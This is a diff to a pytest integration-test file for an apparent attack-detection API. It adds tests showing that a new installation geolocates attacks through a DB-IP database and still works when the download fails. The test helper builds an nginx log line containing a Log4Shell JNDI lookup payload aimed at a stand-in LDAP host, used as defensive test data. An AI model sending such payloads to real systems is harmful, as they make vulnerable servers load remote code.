@@ -9,8 +9,10 @@ Checks that the settings documented for tuning arrive in the
 pipeline, that a Redis or an nginx log that cannot be used is
 reported by /ready while the API stays up, that a Redis that
 does not answer holds up one request and not each of them,
-that an empty database can be queried after the first start
-and an old one is migrated by it, that a second start
+that a new installation knows where its first attack came
+from, and one that cannot download the GeoIP databases works
+without, that an empty database can be queried after the first
+start and an old one is migrated by it, that a second start
 continues in the nginx log where the first one stopped, and
 that shutdown ends every background task
 
@@ -19,6 +21,7 @@ Connects to:
   core/redis_manager    - connect, ping, RedisBreaker
   core/migrations       - upgrade_database
   core/ingestion/tailer - LogTailer
+  core/enrichment/geoip - GeoIPService
   api/health            - /ready
   api/ingest            - /ingest/batch
   api/threats           - /threats
@@ -30,6 +33,7 @@ import os
 from collections.abc import AsyncIterator
 from contextlib import asynccontextmanager
 from pathlib import Path
+from typing import Any
 
 import pytest
 from alembic import command
@@ -44,6 +48,7 @@ from app.config import settings
 from app.core.ingestion import tailer as tailer_module
 from app.core.migrations import ALEMBIC_INI, alembic_config
 from app.factory import create_app
+from tests.dbip_server import DbIpServer
 
 
 POLL_SECONDS = 0.02
@@ -62,12 +67,12 @@ def log(monkeypatch: pytest.MonkeyPatch) -> Path:
     return path
 
 
-def _attack(path: str) -> str:
+def _attack(path: str, ip: str = "203.0.113.7") -> str:
     """
     Log line of an attack that is stored without models and without Redis
     """
     return (
-        f'203.0.113.7 - - [22/Dec/2026:15:00:00 +0000] "GET {path}?x='
+        f'{ip} - - [22/Dec/2026:15:00:00 +0000] "GET {path}?x='
         '${jndi:ldap://198.51.100.66/a} HTTP/1.1" 200 512 "-" "curl/8.11.1"\n'
     )
 
@@ -88,16 +93,23 @@ async def _running() -> AsyncIterator[tuple[FastAPI, AsyncClient]]:
         yield app, client
 
 
-async def _attacked_paths(client: AsyncClient, count: int) -> set[str]:
+async def _stored_events(client: AsyncClient, count: int) -> list[dict[str, Any]]:
     """
-    Paths of the stored events, once there are this many
+    The stored events, once there are this many
     """
-    events: list[dict[str, object]] = []
+    events: list[dict[str, Any]] = []
     async with asyncio.timeout(TIMEOUT_SECONDS):
         while len(events) < count:
             await asyncio.sleep(POLL_SECONDS)
             events = (await client.get("/threats")).json()["items"]
-    return {event["request_path"] for event in events}
+    return events
+
+
+async def _attacked_paths(client: AsyncClient, count: int) -> set[str]:
+    """
+    Paths of the stored events, once there are this many
+    """
+    return {event["request_path"] for event in await _stored_events(client, count)}
 
 
 async def test_unusable_redis_is_reported(capsys: pytest.CaptureFixture[str]) -> None:
@@ -132,6 +144,49 @@ async def test_silent_redis_costs_the_application_one_timeout(
         assert len(await _attacked_paths(client, len(lines))) == len(lines)
 
     assert len(mute_redis) == 2
+
+
+async def test_new_installation_locates_its_first_attack(
+    dbip_server: DbIpServer,
+) -> None:
+    """
+    Without an account or a setting, the API says where an attack came from,
+    through whose network, and whom to credit for that
+    """
+    async with _running() as (_, client):
+        line = _attack("/located", ip = "8.8.8.8")
+        await client.post("/ingest/batch", json = {"lines": [line]})
+        [event] = await _stored_events(client, 1)
+
+    assert event["geo"] == {
+        "country": "US",
+        "country_name": "United States",
+        "city": "Mountain View",
+        "lat": 37.422,
+        "lon": -122.085,
+        "asn": 15169,
+        "org": "Google LLC",
+        "source": "DB-IP",
+    }
+
+
+async def test_start_without_locations_is_a_start(
+    capsys: pytest.CaptureFixture[str],
+) -> None:
+    """
+    While DB-IP cannot be reached, attacks are stored without a location, and
+    the log says why
+    """
+    async with _running() as (_, client):
+        line = _attack("/unlocated", ip = "8.8.8.8")
+        await client.post("/ingest/batch", json = {"lines": [line]})
+        [event] = await _stored_events(client, 1)
+    lines = [json.loads(line) for line in capsys.readouterr().out.splitlines()]
+    warnings = [line["message"] for line in lines if line["level"] == "WARNING"]
+
+    assert {*event["geo"].values()} == {None}
+    assert "No GeoIP city database yet — countries and cities are unknown" in warnings
+    assert any("dbip-city-lite not downloaded: Connect" in text for text in warnings)
 
 
 @pytest.mark.skipif(os.geteuid() == 0, reason = "root can read every file")
